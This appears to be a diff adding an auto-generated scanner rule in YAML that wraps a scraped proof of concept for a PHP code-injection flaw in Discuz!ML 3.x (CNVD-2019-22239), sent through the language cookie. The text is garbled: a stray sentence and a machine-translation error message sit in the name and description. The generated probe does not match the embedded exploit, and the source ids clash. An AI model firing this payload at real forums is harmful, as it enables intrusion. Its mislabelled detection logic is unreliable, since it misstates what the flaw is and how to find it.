@@ -1,0 +1,138 @@
+Id:
+VulnIde: 'vuln-Tss-13439'
+Name: '第一个是“我是女人”。poc-yaml-discuz-ml3x-cnvd-2019-22239'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/flaw/show/CNVD-2019-22239'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】第一个是“我是女人”。poc-yaml-discuz-ml3x-cnvd-2019-22239
+  
+  【复现要点（语料节选）】
+  %3Cbr%3E第一个是“我是女人”。poc-yaml-discuz-ml3x-cnvd-2019-22239%3Cbr%3E%3Cbr%3E您提供的文本是空白，无法进行翻译。请提供要翻译的文本。%3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3Ename: poc-yaml-discuz-ml3x-cnvd-2019-22239
+  manual: true
+  transport: http
+  set:
+   r1: randomInt(800000000, 1000000000)
+  rules:
+   r0:
+   request:
+   cache: true
+   method: GET
+   path: /forum.php
+   follow_redirects: false
+   expression: response.status == 200
+   output:
+   search: '"cookiepre = ''(?P%3Ctoken%3E[\\w_]+)''".bsubmatch(response.body)'
+   token: search["token"]
+   r1:
+   request:
+   cache: true
+   method: GET
+   path: /forum.php
+   headers:
+   Cookie: '{{token}}language=sc''.print(md5({{r1}})).'''
+   follow_redirects: false
+   expression: response.status == 200 && response.body.bcontains(bytes(md5(string(r1))))
+  expression: r0() && r1()
+  detail:
+   author: X.Yang
+   links:
+   - https://www.cnvd.org.cn/flaw/show/CNVD-2019-22239
+   Discuz_version: Discuz!ML 3.x
+  %3C/pre%3E%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20241126/discuz-ml3x-cnvd-2019-22239.yaml|" title="discuz-ml3x-cnvd-2019-22239.yaml"%3Ediscuz-ml
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-26153）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=126153
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 第一个是“我是女人”。poc-yaml-discuz-ml3x-cnvd-2019-22239
+    Description: |
+      【语料描述】第一个是“我是女人”。poc-yaml-discuz-ml3x-cnvd-2019-22239
+      
+      【复现要点（语料节选）】
+      %3Cbr%3E第一个是“我是女人”。poc-yaml-discuz-ml3x-cnvd-2019-22239%3Cbr%3E%3Cbr%3E您提供的文本是空白，无法进行翻译。请提供要翻译的文本。%3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3Ename: poc-yaml-discuz-ml3x-cnvd-2019-22239
+      manual: true
+      transport: http
+      set:
+       r1: randomInt(800000000, 1000000000)
+      rules:
+       r0:
+       request:
+       cache: true
+       method: GET
+       path: /forum.php
+       follow_redirects: false
+       expression: response.status == 200
+       output:
+       search: '"cookiepre = ''(?P%3Ctoken%3E[\\w_]+)''".bsubmatch(response.body)'
+       token: search["token"]
+       r1:
+       request:
+       cache: true
+       method: GET
+       path: /forum.php
+       headers:
+       Cookie: '{{token}}language=sc''.print(md5({{r1}})).'''
+       follow_redirects: false
+       expression: response.status == 200 && response.body.bcontains(bytes(md5(string(r1))))
+      expression: r0() && r1()
+      detail:
+       author: X.Yang
+       links:
+       - https://www.cnvd.org.cn/flaw/show/CNVD-2019-22239
+       Discuz_version: Discuz!ML 3.x
+      %3C/pre%3E%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20241126/discuz-ml3x-cnvd-2019-22239.yaml|" title="discuz-ml3x-cnvd-2019-22239.yaml"%3Ediscuz-ml
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-26153）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-26153)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-26153). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
